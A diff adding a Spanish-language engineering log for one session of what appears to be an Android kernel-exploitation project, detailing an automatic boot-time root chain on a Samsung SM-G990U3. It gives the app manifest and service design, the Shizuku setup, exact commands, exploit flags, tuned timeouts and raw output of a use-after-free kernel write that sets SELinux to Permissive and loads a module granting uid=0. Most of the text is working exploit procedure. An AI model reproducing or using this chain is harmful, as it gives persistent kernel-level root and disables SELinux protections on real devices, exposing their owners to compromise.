@@ -1,0 +1,187 @@
+Sesión 11 — Auto-trigger en boot vía Shizuku-Next (2026-12-19)
+==============================================================
+
+RESULTADO CORTO
+---------------
+- Auto-trigger en boot: FUNCIONA sin intervención del host (adb solo para
+  observar; el arranque de Shizuku y el exploit los hace el dispositivo).
+- Cadena: BootRoot (app mínima) recibe BOOT_COMPLETED -> ForegroundService
+  specialUse -> Shizuku API (Shizuku.newProcess) ->
+  /data/local/tmp/auto_root_cmd.sh -> poc_write_5.4 (SELinux Permissive) ->
+  poc_capmod + mod_kdp_root.ko -> uid=0 efímero (comando de verificación) ->
+  log en /sdcard/auto_root_log.txt.
+- Shizuku-Next arranca solo en boot vía wireless debugging (pairing guardado,
+  start_on_boot=true, watchdog=true). FOTA-agent (com.sdet.fotaagent) NO existe
+  en el dispositivo; no se usó System UID start.
+- Último reboot: boot_completed 20:09:30; shizuku_server PID 7641 ~20:09:58;
+  auto_root_log inicio 20:10:00; end 20:10:24 (~54 s tras boot_completed).
+  Log: uid=0(root), Permissive, CapPrm/CapEff/CapBnd=0x3fffffffff,
+  AUTO_ROOT_DONE.
+- Estado final: Permissive, mod_kdp_root cargado, shizuku_server shell 2000
+  activo, sin shell root abierta, sin panic.
+
+PRERREQUISITOS / DEVICE
+-----------------------
+- SM-G990U3 (r9q), Android 16 (SDK 36), kernel 5.4.289-qgki, Enforcing al boot.
+- com.sdet.fotaagent: ausente (pm list packages).
+- Shizuku oficial/otro: ausente (no hubo que desinstalar).
+- Termux 0.119.0-beta.3 (F-Droid) ya instalado; Termux:Boot F-Droid se instaló
+  para probar y se desinstaló al final (JobScheduler bloqueado por thermal).
+
+SHIZUKU-NEXT
+------------
+- APK: v14.0.46-next (shizuku-next.apk, 7,682,750 B), SHA-256
+  REDACTED_HEX64.
+- Instalado con `adb install -r apk/shizuku-next-v14.0.46.apk`.
+- Permisos concedidos vía `pm grant`: POST_NOTIFICATIONS,
+  WRITE_SECURE_SETTINGS, NEARBY_WIFI_DEVICES; battery whitelist
+  `cmd deviceidle whitelist +moe.shizuku.privileged.api`.
+- Arranque inicial probado con libshizuku.so vía `adb shell`:
+  `/data/app/.../lib/arm64/libshizuku.so` -> `shizuku_server pid ...`.
+- Wireless debugging: activado desde la UI de Opciones de desarrollador
+  (switch + "Permitir siempre en esta red" para REDACTED_SSID). El
+  `settings put global adb_wifi_enabled 1` directo se revertía a 0.
+- Pairing: se habilitó el servicio de accesibilidad de Shizuku-Next y se usó
+  "Automático". El servicio busca textos en inglés ("Wireless debugging",
+  "Pair device with pairing code") y el sistema estaba en español; se puso
+  solo Settings en inglés con
+  `cmd locale set-app-locales com.android.settings --locales en-US`, se
+  completó el pairing (dispositivo "shizuku" en Paired devices) y luego se
+  revirtió (`cmd locale set-app-locales com.android.settings` -> []).
+- Prefs verificadas antes del reboot (settings.xml de Shizuku-Next):
+  start_method=0 (Wireless), start_on_boot=true, watchdog=true,
+  adb_paired=true, setup_done=true, manually_stopped=false.
+- Tras reboot: Shizuku-Next reactivó wireless debugging (adb_wifi_enabled=1)
+  y arrancó shizuku_server en modo Inalámbrico sin adb del host.
+
+APP BOOTROOT (Opción B, app mínima)
+-----------------------------------
+- Fuente en `apk/bootroot/`:
+  - AndroidManifest.xml: RECEIVE_BOOT_COMPLETED, FOREGROUND_SERVICE,
+    FOREGROUND_SERVICE_SPECIAL_USE, moe.shizuku.manager.permission.API_V23;
+    MainActivity; BootReceiver (BOOT_COMPLETED + dev.local.bootroot.TEST);
+    BootService (foregroundServiceType="specialUse"); ShizukuProvider
+    (authorities dev.local.bootroot.shizuku, permission
+    INTERACT_ACROSS_USERS_FULL); meta-data moe.shizuku.client.V3_SUPPORT=true.
+  - BootReceiver: en BOOT_COMPLETED (o TEST) llama
+    startForegroundService(BootService).
+  - BootService: startForeground tipo specialUse; hilo que espera
+    Shizuku.pingBinder(), reintenta Shizuku.checkSelfPermission() hasta 20 s
+    (race de attachApplication) y llama por reflexión Shizuku.newProcess
+    ("/system/bin/sh","-c","/system/bin/sh /data/local/tmp/auto_root_cmd.sh").
+  - MainActivity: extra booleano `run=true` inicia BootService (para test).
+- Build: JDK 17 Temurin + build-tools r34 + platform-35 + Shizuku API/provider
+  13.1.5 (api, provider, aidl, shared AARs) + annotation 1.3.0. aapt2 link,
+  javac -source 8 -target 8, d8, zip classes.dex, zipalign, apksigner v3.
+  APK: `apk/bootroot/bootroot.apk`.
+- Instalación: OBLIGATORIO `adb install --no-incremental -r bootroot.apk`.
+  Con instalación incremental por defecto, system_server cayó 3 veces
+  (`Performing Incremental Install` -> `Failure calling service package:
+  Broken pipe (32)`; system_server reiniciado, uptime continuo, sin panic).
+  Con `--no-incremental`: `Performing Streamed Install` -> `Success`.
+- Permiso: `pm grant dev.local.bootroot moe.shizuku.manager.permission.API_V23`
+  (rc=0). Grant en `/data/user_de/0/com.android.shell/shizuku.json` escrito
+  como shell:
+  {"version":2,"packages":[{"uid":REDACTED_UID,"flags":2,"packages":["dev.local.bootroot"]}]}
+  Finalmente se dejó solo esta entrada (se eliminó la de Termux).
+- Se lanzó MainActivity una vez para salir de stopped.
+
+AUTO_ROOT_CMD / BINARIOS
+------------------------
+- `/data/local/tmp/auto_root_cmd.sh`:
+  - redirige todo a `/sdcard/auto_root_log.txt`;
+  - espera hasta 20 s a que loadavg<15 (no competir con el boot);
+  - hasta 5 intentos de `poc_write_5.4 --selinux-only --enforcing-global
+    --spray 4096 --spread 300`, comprobando `getenforce` == Permissive;
+  - hasta 3 intentos de `poc_capmod --write-caps --load-kdp-root
+    /data/local/tmp/mod_kdp_root.ko --shell-cmd 'id; getenforce; sed ...;
+    echo AUTO_ROOT_DONE'`, comprobando `/proc/modules` mod_kdp_root.
+- `poc_write_5.4` y `poc_capmod` reconstruidos con:
+  `find_new_event(..., 9000)`, `pump_until_start(..., 9000)`,
+  `pump_drain(..., 1000)` (antes 3000/3000/500). Motivo: bajo carga de
+  arranque el probe hid-wacom tardaba >3 s y fallaba con
+  `[-] no evdev node for anchor index 2285` -> `KASLR leak failed`.
+  Backups: builds/poc_write_5.4.orig, builds/poc_capmod.orig.
+- `mod_kdp_root.ko` (fixed DEFEX sync) en /data/local/tmp.
+
+PRUEBAS DE REINICIO / RESULTADOS
+--------------------------------
+1) Primer boot con Termux:Boot rish (descartado): Shizuku arrancó solo
+   (PID 5874, 19:42:27), pero Termux:Boot JobScheduler job #1000 quedó
+   `Ready: false`, `Restricted due to: thermal` (Thermal Status 3, BAT 43 C);
+   no ejecutó el script. Termux:Boot desinstalado al final.
+2) Primer boot con BootRoot (receiver clásico): auto-trigger se disparó;
+   `poc_write_5.4` falló KASLR leak por evdev 3 s -> `write_selinux_rc=1`,
+   `finit_module EPERM errno=1`, device quedó Enforcing estable.
+3) Boot con timeouts 9 s: `poc_write_5.4` OK (Permissive), `poc_capmod` falló
+   KASLR leak (6 anchors) -> `capmod_rc=1`, sin uid=0, Permissive.
+4) Boot con retries + espera 60 s en receiver: mató el BroadcastReceiver por
+   timeout (~60 s) y con ello el cliente/remote Shizuku a mitad de script
+   (log cortado tras UAF write dispatched; Permissive, sin módulo).
+5) Fix: BootService FGS specialUse (mantiene cliente vivo) + espera 20 s;
+   TEST vía MainActivity run=true: OK (uid=0, Permissive, módulo).
+6) Boot final (definitivo): boot_completed 20:09:30; Shizuku PID 7641
+   20:09:58; log inicio 20:10:00; end 20:10:24.
+   Salida cruda completa: `logs/s11_auto_root_log_final.txt`.
+   Estado final: `logs/s11_final_state.txt`.
+
+Salida cruda resumida del boot final:
+=== auto_root start Sat Dec 19 20:10:00 -05 2026 ===
+[*] waited 20s for load, loadavg=18.55 5.78 2.01 5/4892 11654
+=== selinux write try 1 ===
+[+] worker.func(CFI thunk) = 0xffffffc01183bc94
+[+] slide = 0x78000 (4KB aligned)
+[+] target = 0xffffffc0134c1414 ... [selinux_enforcing global] [zero write]
+[+] UAF write dispatched at 0xffffffc0134c1414
+write_selinux_rc=0 enforce=Permissive
+=== capmod try 1 ===
+...
+[+] child finit_module(/data/local/tmp/mod_kdp_root.ko): ret=0 errno=0 (Success) in_proc_modules=1
+[+] after mod: child uid=0 euid=0 CapEff=0x3fffffffff
+[+] after mod: child caps: CapInh 0, CapPrm/CapEff/CapBnd 0x0000003fffffffff, CapAmb 0
+...
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+Permissive
+Uid: 0 0 0 0
+Gid: 0 0 0 0
+...
+AUTO_ROOT_DONE
+capmod_rc=0
+capmod_ok=1
+=== auto_root end Sat Dec 19 20:10:24 -05 2026 ===
+
+Estado final (20:11:13):
+Permissive
+mod_kdp_root 24576 0 - Live ...
+7641 shell shizuku_server
+7993 u0_aREDACTED dev.local.bootroot (proceso cacheado; sin shell root)
+adb_wifi_enabled=1, service.adb.tls.port=36039
+
+CONFIGURACIÓN FINAL PERSISTENTE
+-------------------------------
+- Shizuku-Next instalado v14.0.46-next, con start_on_boot=true,
+  watchdog=true, start_method=Wireless, adb_paired=true.
+- BootRoot instalado (dev.local.bootroot), permiso API_V23 concedido,
+  grant en shizuku.json uid=REDACTED_UID flags=2.
+- Termux:Boot desinstalado; quedan archivos .rish y
+  .termux/boot/10_auto_root.sh en el home de Termux (inertes sin Termux:Boot).
+- Settings per-app locale revertido a default; accesibilidad de pairing
+  deshabilitada (enabled_accessibility_services=null, accessibility_enabled=0).
+- Wireless debugging habilitado por UI con "Permitir siempre en esta red".
+- Sin cambios en /system ni particiones; sin panic; sin shell root abierta.
+
+NOTAS PARA AUTO-LOADER FUTURO
+-----------------------------
+- FOTA-agent ausente => no usar System UID start; usar wireless debugging
+  (paired) o root.
+- El trigger de boot debe vivir en un ForegroundService (specialUse) desde
+  BOOT_COMPLETED para no morir por broadcast timeout mientras corre la cadena
+  (poc_write + poc_capmod pueden tardar 20-60 s bajo carga de boot).
+- Bajo carga de arranque, usar timeouts de evdev >=9 s y reintentos; esperar
+  ~20 s a que baje loadavg antes de lanzar el leak/write.
+- Instalar APKs propios con `adb install --no-incremental` en este dispositivo
+  (incremental tumba system_server).
+- Si se usa Shizuku-Next pairing automático con UI en español, poner
+  temporalmente Settings en en-US y revertir después.
+- El dispositivo queda Permissive tras el auto-trigger; cualquier reversión a
+  Enforcing debe hacerse desde fuera (primitiva Sesión 5), no desde el shell.
